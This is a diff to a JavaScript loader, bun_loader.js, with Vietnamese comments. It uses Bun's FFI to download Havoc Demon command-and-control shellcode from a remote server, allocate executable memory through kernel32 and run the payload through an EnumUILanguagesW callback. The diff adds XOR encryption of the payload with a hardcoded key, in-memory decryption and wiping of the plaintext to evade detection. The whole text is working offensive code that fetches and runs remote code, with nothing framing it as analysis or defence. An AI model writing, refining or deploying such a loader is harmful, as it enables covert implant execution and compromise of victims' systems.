@@ -1,8 +1,10 @@
 // bun_loader.js — BYOSI: Bun (bun:ffi) nạp Havoc Demon shellcode vào bộ nhớ
 // Chạy: bun.exe run bun_loader.js   (Bun chính thức, Authenticode: Codeblog CORP)
+// Shellcode được XOR (key "S7K3y-2026") trước khi phục vụ; loader giải mã trong bộ nhớ.
 import { dlopen, FFIType, ptr } from "bun:ffi";
 
-const SHELLCODE_URL = "http://192.168.100.1:8080/demon.x64.bin";
+const SHELLCODE_URL = process.argv[2] || "http://192.168.100.1:8080/demon.x64.bin.xor";
+const XOR_KEY = new TextEncoder().encode("S7K3y-2026");
 const MEM_COMMIT = 0x1000;
 const MEM_RESERVE = 0x2000;
 const PAGE_EXECUTE_READWRITE = 0x40;
@@ -13,6 +15,9 @@ if (!res.ok) {
   process.exit(1);
 }
 const shellcode = new Uint8Array(await res.arrayBuffer());
+for (let i = 0; i < shellcode.length; i++) {
+  shellcode[i] ^= XOR_KEY[i % XOR_KEY.length];
+}
 
 const kernel32 = dlopen("kernel32.dll", {
   GetCurrentProcess: { args: [], returns: FFIType.ptr },
@@ -36,5 +41,6 @@ if (!exec) {
   process.exit(1);
 }
 msvcrt.symbols.memcpy(exec, ptr(shellcode), shellcode.byteLength);
+shellcode.fill(0); // xoá plaintext khỏi heap JS; chỉ còn trong vùng exec
 kernel32.symbols.EnumUILanguagesW(exec, 0, 0);
 setInterval(() => {}, 1 << 30);
